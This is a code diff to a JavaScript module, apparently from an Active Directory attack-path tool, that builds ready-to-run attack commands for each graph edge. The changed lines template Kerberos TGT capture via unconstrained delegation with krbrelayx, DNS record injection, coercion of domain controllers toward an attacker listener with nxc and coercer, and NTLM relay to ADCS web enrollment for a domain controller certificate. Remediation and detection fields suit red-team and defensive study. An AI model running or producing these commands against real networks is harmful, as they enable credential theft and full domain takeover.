@@ -808,8 +808,8 @@ export const EDGE_INTEL = {
     mitre: "T1558 (Kerberos TGT Capture via Unconstrained Delegation)",
     summary: "Computer trusts incoming Kerberos TGT forwarding (TRUSTED_FOR_DELEGATION). Coercing a DC or Tier-0 principal to authenticate leaks a forwardable Tier-0 TGT in LSASS.",
     linuxAbuse: ({ tgtName, dc }) =>
-      `# Terminal 1: Listen for coerced Kerberos TGT\n` +
-      `krbrelayx.py -hashes :<comp_nt>\n` +
+      `# Terminal 1: Listen for coerced Kerberos TGT with the computer's AES key\n` +
+      `krbrelayx.py -aesKey <aes256_key>\n` +
       `# Terminal 2: Coerce Domain Controller toward ${stripDomain(tgtName)}\n` +
       `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=${stripDomain(tgtName)}`,
     windowsAbuse: () =>
@@ -829,10 +829,12 @@ export const EDGE_INTEL = {
       const dns = (action) => `dnstool.py ${me} -r '<listener>.${dom}' -a ${action} -d <attacker_ip> ${dc}`;
       // A computer may add names under its own domain to itself; a user needs rights on its own SPN.
       const own = srcKind === "Computer" ? " --additional" : "";
+      // Tickets for a computer are encrypted with its AES key; a user account may have RC4 only.
+      const key = srcKind === "Computer" ? "-aesKey <aes256_key>" : "-hashes 'aad3b435b51404eeaad3b435b51404ee:<nt_hash>'";
       return `# Give ${srcSam} an SPN for a new host name (krbrelayx tools)\n${spn(own)}\n` +
         `# Point that name at your listener in DNS\n${dns("add")}\n` +
         `# Terminal 1: Listen with ${srcSam}'s keys for coerced Kerberos TGTs\n` +
-        `krbrelayx.py -hashes 'aad3b435b51404eeaad3b435b51404ee:<nt_hash>'\n` +
+        `krbrelayx.py ${key}\n` +
         `# Terminal 2: Coerce the DC toward that name\n` +
         `coercer coerce -t ${dc} -l '<listener>.${dom}' -u '<user>' -p '<pass>' -d ${dom}\n` +
         `# Or with the printer bug alone\n` +
@@ -1319,7 +1321,7 @@ export const EDGE_INTEL = {
     summary: "CA HTTP Web Enrollment endpoint accepts NTLM authentication without Extended Protection for Authentication (EPA), permitting relayed Domain Controller coercion.",
     linuxAbuse: ({ tgtName, dom, dc }) =>
       `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
-      `impacket-ntlmrelayx -t 'http://<ca_host>/certsrv/certfnsh.asp' --adcs --template DomainController\n` +
+      `impacket-ntlmrelayx -t 'http://<ca_host>/certsrv/certfnsh.asp' -smb2support --adcs --template DomainController\n` +
       `# Terminal 2: Coerce Domain Controller authentication\n` +
       `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=<attacker_ip>\n` +
       `# Step 3: Log in as the DC with the certificate the relay saved, and get its NT hash\n` +
@@ -1774,7 +1776,7 @@ export const EDGE_INTEL = {
     linuxAbuse: (ctx) => relayToLDAP(ctx, "ldap"),
     windowsAbuse: () =>
       `# Check WebClient service status on the target (relay runs from Linux)\n` +
-      `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
+      `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\\\<host> query webclient`,
     opsec: "HTTP (WebDAV) authentication from the target to the attacker, then an LDAP modify of msDS-AllowedToActOnBehalfOfOtherIdentity (Event ID 5136).",
     remediation: "Enforce LDAP signing on every DC and disable WebClient where it is not needed.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToLDAP"]
